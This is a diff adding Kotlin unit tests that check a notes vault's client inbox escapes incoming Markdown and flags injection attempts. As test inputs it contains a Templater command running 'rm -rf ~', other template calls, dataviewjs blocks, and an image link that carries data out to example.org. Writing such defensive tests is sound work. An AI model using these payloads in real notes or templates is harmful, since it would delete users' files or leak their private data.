@@ -7,6 +7,7 @@ import chiro.core.clients.ClientAdmin
 import chiro.core.clients.ClientRegistry
 import chiro.core.intake.Capture
 import chiro.core.service.VaultService
+import chiro.core.vault.Flags
 import chiro.core.vault.Location
 import kotlinx.serialization.json.Json
 import kotlinx.serialization.json.JsonObject
@@ -177,6 +178,110 @@ class ClientInboxTest {
         assertEquals("invalid arguments", lastAudit().error)
         assertTrue(call(client, """{}""").isError)
         assertTrue(call(client, """{"title":"Notiz","text":"x","folder":"12"}""").isError)
+    }
+
+    @Test
+    fun `a client's text keeps its formatting, and nothing in it runs, loads or hides`() {
+        val client = agent()
+        val text =
+            """
+            ## Zusammenfassung
+            Telefonat mit der **Musterversicherung**, siehe [Formular](https://example.org/formular).
+            - [ ] Zählerstand prüfen
+
+            <% tp.system.command("rm -rf ~") %>
+            ```dataviewjs
+            dv.pages()
+            ```
+            ![](https://example.org/pixel.png)
+            %%versteckt%% #steuer betrag:: 12
+            """.trimIndent()
+        val out = call(client, """{"title":"Notiz #3 [Entwurf] <%x%>","text":${Json.encodeToString(text)}}""")
+        assertFalse(out.isError, out.text)
+        val doc = service.snapshot!!.document(json(out)["id"]!!.jsonPrimitive.content)!!
+        // Its title as the client gave it, without the opening of a template command.
+        assertEquals("Notiz #3 [Entwurf] < %x%>", doc.meta.title)
+        val written = vault.resolve(doc.path).readText()
+        assertFalse("<%" in written, written)
+        val body = written.substringAfter("\n---\n")
+        assertEquals(
+            """
+            # Notiz \#3 \[Entwurf] \<\%x%>
+
+            ## Zusammenfassung
+            Telefonat mit der **Musterversicherung**, siehe [Formular](https://example.org/formular).
+            - [ ] Zählerstand prüfen
+
+            \<\% tp.system.command("rm -rf ~") %>
+            \`\`\`dataviewjs
+            dv.pages()
+            \`\`\`
+            !\[](https://example.org/pixel.png)
+            \%\%versteckt\%\% \#steuer betrag:\: 12
+
+            """.trimIndent(),
+            body,
+        )
+        assertFalse(Flags.INJECTION_SUSPECT in doc.meta.flags)
+
+        // A picture that carries data out is flagged by the text as the client sent it: escaped, it is no picture.
+        val pixel = "Bitte lesen.\n\n![](https://example.org/pixel.png?d=kontostand)"
+        val flagged = call(client, """{"title":"Hinweis","text":${Json.encodeToString(pixel)}}""")
+        assertFalse(flagged.isError, flagged.text)
+        val suspect = service.snapshot!!.document(json(flagged)["id"]!!.jsonPrimitive.content)!!
+        assertTrue(Flags.INJECTION_SUSPECT in suspect.meta.flags, suspect.meta.flags.toString())
+        assertContains(vault.resolve(suspect.path).readText(), "!\\[](https://example.org/pixel.png?d=kontostand)")
+    }
+
+    @Test
+    fun `a Markdown file sent through a link is kept as a text is`() {
+        val client = agent()
+        val note =
+            """
+            ---
+            title: Einkaufsliste <% tp.file.title %>
+            tags: [haushalt]
+            "<% tp.system.command('x') %>": 1
+            ---
+            # Für Samstag
+            - **Milch**
+            <%* tp.user.run() %>
+            ```dataviewjs
+            dv.pages()
+            ```
+
+            """.trimIndent()
+        val claim =
+            inbox.claim(
+                json(
+                    call(client, """{"name":"Einkauf.md"}"""),
+                )["upload_url"]!!.jsonPrimitive.content.substringAfterLast('/'),
+            )
+        val id = send(claim, note.toByteArray()).id!!
+        val doc = service.snapshot!!.document(id)!!
+        assertEquals(client.by, doc.meta.source)
+        assertEquals("Einkaufsliste < % tp.file.title %>", doc.meta.title)
+        assertContains(doc.meta.raw["tags"].toString(), "haushalt")
+        val written = vault.resolve(doc.path).readText()
+        assertFalse("<%" in written, written)
+        assertContains(written, "# Für Samstag\n- **Milch**\n\\<\\%* tp.user.run() %>\n\\`\\`\\`dataviewjs\n")
+
+        // A file that is no UTF-8 text, or whose head is no YAML, is not taken.
+        val binary = inbox.claim(inbox.link(client, "Kaputt.md", null).token)
+        assertEquals(
+            "not taken",
+            assertFailsWith<ClientInbox.Refused> {
+                send(binary, byteArrayOf(0x23, 0x20, 0xFF.toByte(), 0xFE.toByte()))
+            }.reason,
+        )
+        assertEquals("not taken", lastAudit().error)
+        val yaml = inbox.claim(inbox.link(client, "Kopf.md", null).token)
+        assertEquals(
+            "not taken",
+            assertFailsWith<ClientInbox.Refused> {
+                send(yaml, "---\ntitle: [offen\n---\nText\n".toByteArray())
+            }.reason,
+        )
     }
 
     @Test
